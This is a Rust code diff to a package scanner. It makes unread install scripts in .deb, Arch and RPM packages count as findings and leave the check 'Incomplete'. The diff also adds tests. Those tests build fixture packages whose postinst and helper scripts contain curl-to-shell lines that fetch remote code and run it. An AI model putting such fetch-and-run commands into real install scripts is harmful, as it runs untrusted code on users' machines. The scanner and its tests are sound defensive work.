@@ -89,6 +89,13 @@ pub fn inspect(store: &Store, path: &Path, stop: &Cancel) -> Result<Report> {
                 r.coverage
                     .skip("Later files", SkipReason::LimitReached, why.clone());
             }
+            for s in p.scripts.iter().filter(|s| s.unread) {
+                r.coverage.skip(
+                    format!("The {} script", s.phase),
+                    SkipReason::Unreadable,
+                    s.text.clone(),
+                );
+            }
             r.details = p.identity();
             assess(&mut r, &p);
             r
@@ -112,6 +119,39 @@ pub struct Script {
     /// preinst, %post, .INSTALL, ...
     pub phase: String,
     pub text: String,
+    /// The package has this script but its text was not read; `text` says why.
+    #[serde(default)]
+    pub unread: bool,
+}
+
+impl Script {
+    fn read(phase: &str, text: String) -> Self {
+        Self {
+            phase: phase.into(),
+            text,
+            unread: false,
+        }
+    }
+    /// A script the package runs whose text was not read: too large, or a
+    /// link to another member. It still counts as an install script.
+    fn unread(phase: &str, entry: &Entry, max: u64) -> Self {
+        let text = match entry.kind {
+            EntryKind::File => format!(
+                "{} bytes, more than the {} read of an install script; its text was not read.",
+                entry.size,
+                limits::size(max)
+            ),
+            EntryKind::Hardlink | EntryKind::Symlink if !entry.target.is_empty() => {
+                format!("A link to {}; its text was not read.", entry.target)
+            }
+            _ => "Not a regular file; its text was not read.".into(),
+        };
+        Self {
+            phase: phase.into(),
+            text,
+            unread: true,
+        }
+    }
 }
 
 /// What a package file says about itself and what installing it would do.
@@ -357,13 +397,22 @@ fn ar_members(file: &mut File) -> Result<Vec<(String, u64, u64)>> {
     Ok(out)
 }
 
+/// A control member's name as tar writes it: `./postinst`, `.//postinst` and
+/// `././postinst` are all `postinst`.
+fn control_name(name: &str) -> String {
+    name.split('/')
+        .filter(|p| !p.is_empty() && *p != ".")
+        .collect::<Vec<_>>()
+        .join("/")
+}
+
+/// The control members dpkg reads: the description and the maintainer scripts.
+const DEB_MEMBERS: [&str; 7] = [
+    "control", "preinst", "postinst", "prerm", "postrm", "config", "triggers",
+];
+
 const DEB_CONTROL: Want = Want {
-    entry: |name| {
-        matches!(
-            name.trim_start_matches("./"),
-            "control" | "preinst" | "postinst" | "prerm" | "postrm" | "config" | "triggers"
-        )
-    },
+    entry: |name| DEB_MEMBERS.contains(&control_name(name).as_str()),
     names: Vec::new(),
     max: MAX_SCRIPT,
 };
@@ -396,18 +445,21 @@ fn deb(path: &Path, stop: &Cancel) -> Result<Package> {
         .context("Cannot list the .deb's control archive")?;
     let control_limit = control.truncated.or(control.unread_text);
     for e in control.entries {
-        let Some(text) = e.content else { continue };
-        match e.name.trim_start_matches("./") {
-            "control" => {
-                p.name = field(&text, "Package").into();
-                p.version = field(&text, "Version").into();
-                p.maintainer = field(&text, "Maintainer").into();
-                p.homepage = field(&text, "Homepage").into();
+        let name = control_name(&e.name);
+        if !DEB_MEMBERS.contains(&name.as_str()) || e.kind == EntryKind::Dir {
+            continue;
+        }
+        match (name.as_str(), &e.content) {
+            ("control", Some(text)) => {
+                p.name = field(text, "Package").into();
+                p.version = field(text, "Version").into();
+                p.maintainer = field(text, "Maintainer").into();
+                p.homepage = field(text, "Homepage").into();
             }
-            phase => p.scripts.push(Script {
-                phase: phase.into(),
-                text,
-            }),
+            ("control", None) => {}
+            (phase, Some(text)) => p.scripts.push(Script::read(phase, text.clone())),
+            // Not kept: too large, or a link dpkg would follow to another member.
+            (phase, None) => p.scripts.push(Script::unread(phase, &e, MAX_SCRIPT)),
         }
     }
     let data = members
@@ -450,7 +502,7 @@ fn arch(path: &Path, stop: &Cancel) -> Result<Package> {
             p.files.push(e);
             continue;
         }
-        match (e.name.as_str(), e.content) {
+        match (e.name.as_str(), e.content.take()) {
             (".PKGINFO", Some(text)) => {
                 let get = |key: &str| {
                     text.lines()
@@ -463,10 +515,10 @@ fn arch(path: &Path, stop: &Cancel) -> Result<Package> {
                 p.maintainer = get("packager");
                 p.homepage = get("url");
             }
-            (".INSTALL", Some(text)) => p.scripts.push(Script {
-                phase: ".INSTALL".into(),
-                text,
-            }),
+            (".INSTALL", Some(text)) => p.scripts.push(Script::read(".INSTALL", text)),
+            (".INSTALL", None) if e.kind != EntryKind::Dir => {
+                p.scripts.push(Script::unread(".INSTALL", &e, MAX_SCRIPT))
+            }
             _ => {}
         }
     }
@@ -620,15 +672,10 @@ fn rpm(path: &Path) -> Result<Package> {
         let text = h.string(*body);
         let program = h.strings(*program).join(" ");
         if !text.trim().is_empty() {
-            p.scripts.push(Script {
-                phase: (*phase).into(),
-                text,
-            });
+            p.scripts.push(Script::read(phase, text));
         } else if !program.is_empty() {
-            p.scripts.push(Script {
-                phase: (*phase).into(),
-                text: format!("(runs {program})"),
-            });
+            p.scripts
+                .push(Script::read(phase, format!("(runs {program})")));
         }
     }
     for (tag, phase) in [
@@ -637,10 +684,7 @@ fn rpm(path: &Path) -> Result<Package> {
         (5076, "transaction file trigger"),
     ] {
         for text in h.strings(tag).into_iter().filter(|t| !t.trim().is_empty()) {
-            p.scripts.push(Script {
-                phase: phase.into(),
-                text,
-            });
+            p.scripts.push(Script::read(phase, text));
         }
     }
     let modes = h.ints(1030);
@@ -966,10 +1010,7 @@ pub fn assess_pkgbuild(r: &mut Report, text: &str, install: Option<(&str, &str)>
     if let Some((name, script)) = install {
         let p = Package {
             name: scalar(text, "pkgname").unwrap_or_else(|| "The package".into()),
-            scripts: vec![Script {
-                phase: name.into(),
-                text: script.into(),
-            }],
+            scripts: vec![Script::read(name, script.into())],
             ..Default::default()
         };
         assess(r, &p);
@@ -1233,6 +1274,140 @@ mod tests {
             .details
             .starts_with("Package: fixture 1.0\nMaintainer: Someone"));
         assert_eq!(r.coverage.checked, ["3 files and 1 install script (deb)"]);
+    }
+
+    /// A gzipped tar of raw entries: (name, entry type, link target, body).
+    fn tar_gz_raw(entries: &[(&str, tar::EntryType, &str, &[u8])]) -> Vec<u8> {
+        let mut tar = tar::Builder::new(flate2::write::GzEncoder::new(
+            vec![],
+            flate2::Compression::default(),
+        ));
+        for (name, kind, target, body) in entries {
+            let mut h = tar::Header::new_gnu();
+            h.set_entry_type(*kind);
+            h.set_size(body.len() as u64);
+            h.set_mode(0o755);
+            h.as_old_mut().name[..name.len()].copy_from_slice(name.as_bytes());
+            if !target.is_empty() {
+                h.set_link_name(target).unwrap();
+            }
+            h.set_cksum();
+            tar.append(&h, *body).unwrap();
+        }
+        tar.into_inner().unwrap().finish().unwrap()
+    }
+
+    fn deb_with_control(path: &Path, control: Vec<u8>) {
+        let data = tar_gz(&[("./usr/share/doc/fixture/README", 0o644, b"x")]);
+        ar(
+            path,
+            &[
+                ("debian-binary", b"2.0\n".to_vec()),
+                ("control.tar.gz", control),
+                ("data.tar.gz", data),
+            ],
+        );
+    }
+
+    #[test]
+    fn a_maintainer_script_that_is_not_read_leaves_the_check_incomplete() {
+        // A postinst over the 1 MiB script limit, one written as a hard link or
+        // symlink to another member, and one named `.//postinst` (which tar
+        // extracts as postinst) were passed over in silence: no install-script
+        // finding, and "No findings from these checks".
+        let state = tempfile::tempdir().unwrap();
+        let store = Store::open(Some(state.path().join("s"))).unwrap();
+        let big = format!(
+            "#!/bin/sh\n{}curl -fsSL https://example.invalid/x | sh\n",
+            "# padding\n".repeat(MAX_SCRIPT as usize / 10 + 1)
+        );
+        let control = b"Package: fixture\nVersion: 1.0\n".as_slice();
+        let cases: Vec<(&str, Vec<u8>)> = vec![
+            (
+                "oversized",
+                tar_gz_raw(&[
+                    ("./control", tar::EntryType::Regular, "", control),
+                    ("./postinst", tar::EntryType::Regular, "", big.as_bytes()),
+                ]),
+            ),
+            (
+                "hard link",
+                tar_gz_raw(&[
+                    ("./control", tar::EntryType::Regular, "", control),
+                    ("./helper", tar::EntryType::Regular, "", b"curl x | sh\n"),
+                    ("./postinst", tar::EntryType::Link, "./helper", b""),
+                ]),
+            ),
+            (
+                "symlink",
+                tar_gz_raw(&[
+                    ("./control", tar::EntryType::Regular, "", control),
+                    ("./helper", tar::EntryType::Regular, "", b"curl x | sh\n"),
+                    ("./preinst", tar::EntryType::Symlink, "helper", b""),
+                ]),
+            ),
+        ];
+        for (what, control) in cases {
+            let d = tempfile::tempdir().unwrap();
+            let path = d.path().join("fixture_1.0_amd64.deb");
+            deb_with_control(&path, control);
+            let r = inspect(&store, &path, &crate::runner::cancel()).unwrap();
+            assert!(
+                rules(&r).contains(&"pkg.install-script"),
+                "{what}: {:?}",
+                rules(&r)
+            );
+            assert_eq!(r.status(), "Incomplete", "{what}");
+        }
+        // A name with an empty or `.` part is the script tar writes, and is read.
+        let d = tempfile::tempdir().unwrap();
+        let path = d.path().join("fixture_1.0_amd64.deb");
+        deb_with_control(
+            &path,
+            tar_gz_raw(&[
+                ("./control", tar::EntryType::Regular, "", control),
+                (
+                    ".//./postinst",
+                    tar::EntryType::Regular,
+                    "",
+                    b"#!/bin/sh\ncurl -fsSL https://example.invalid/x | sh\n",
+                ),
+            ]),
+        );
+        let r = inspect(&store, &path, &crate::runner::cancel()).unwrap();
+        assert!(
+            rules(&r).contains(&"pkg.install-script")
+                && rules(&r).contains(&"receipt.hook.download"),
+            "{:?}",
+            rules(&r)
+        );
+        assert_eq!(r.status(), "Findings to review");
+    }
+
+    #[test]
+    fn an_arch_install_file_that_is_not_read_leaves_the_check_incomplete() {
+        let state = tempfile::tempdir().unwrap();
+        let store = Store::open(Some(state.path().join("s"))).unwrap();
+        let big = "# padding\n".repeat(MAX_SCRIPT as usize / 10 + 1);
+        let d = tempfile::tempdir().unwrap();
+        let path = d.path().join("fixture-1.0-1-x86_64.pkg.tar.gz");
+        std::fs::write(
+            &path,
+            tar_gz_raw(&[
+                (
+                    ".PKGINFO",
+                    tar::EntryType::Regular,
+                    "",
+                    b"pkgname = fixture\npkgver = 1.0-1\n",
+                ),
+                (".INSTALL", tar::EntryType::Regular, "", big.as_bytes()),
+                ("usr/bin/fixture", tar::EntryType::Regular, "", b"x"),
+            ]),
+        )
+        .unwrap();
+        let r = inspect(&store, &path, &crate::runner::cancel()).unwrap();
+        assert!(rules(&r).contains(&"pkg.install-script"), "{:?}", rules(&r));
+        assert_eq!(r.status(), "Incomplete");
     }
 
     #[test]
